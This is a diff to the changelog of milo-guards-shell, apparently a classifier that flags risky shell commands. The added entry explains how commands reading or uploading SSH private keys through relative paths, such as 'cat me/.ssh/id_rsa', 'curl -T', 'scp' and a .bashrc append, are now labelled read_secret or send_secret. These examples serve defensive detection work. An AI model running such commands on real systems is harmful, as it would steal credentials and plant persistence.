@@ -6,6 +6,20 @@ a caller is here, what it changes inside a guard is in the commits.
 
 ## Unreleased
 
+- `milo-guards-shell`: a relative name after a `cd` to a folder only known when
+  it runs is tried as each tail of the name in the home directory, as a word
+  that spells the folder and then the name is
+  ([#363](https://github.com/camiloazula/milo-guards/issues/363)). The folder
+  may be `/home` or `/`, so in `cd "$X" && cat me/.ssh/id_rsa` the name may be
+  `/home/me/.ssh/id_rsa`: it is `read_secret`, as `cat "$X"/me/.ssh/id_rsa` is,
+  and so are `cat home/me/.ssh/id_rsa`, `cd "$X/sub" && cat me/.ssh/id_rsa`,
+  `cd "$X"; cd sub; cat ../me/.ssh/id_rsa` (and `cd "$X" && cat src/../.ssh/id_rsa`),
+  with `send_secret` for `curl -T me/.ssh/id_rsa URL` and `scp me/.ssh/id_rsa
+  host:`, and the same in cmd and PowerShell; they were `safe`. A write there
+  (`cd "$X" && echo x >> me/.bashrc`) is the write to a file only known when it
+  runs it was, as for `"$X"/me/.bashrc`; a name that is no key
+  (`cat me/notes.txt`, `cat src/main.rs`) stays `safe`. No everyday answer
+  moves.
 - `milo-guards-shell`: a value the line gives a variable, spliced before a
   second variable, is read as the option and file it makes, PowerShell's quoted
   `--upload-file=` is read as the unquoted one, and curl's `--variable name@FILE`
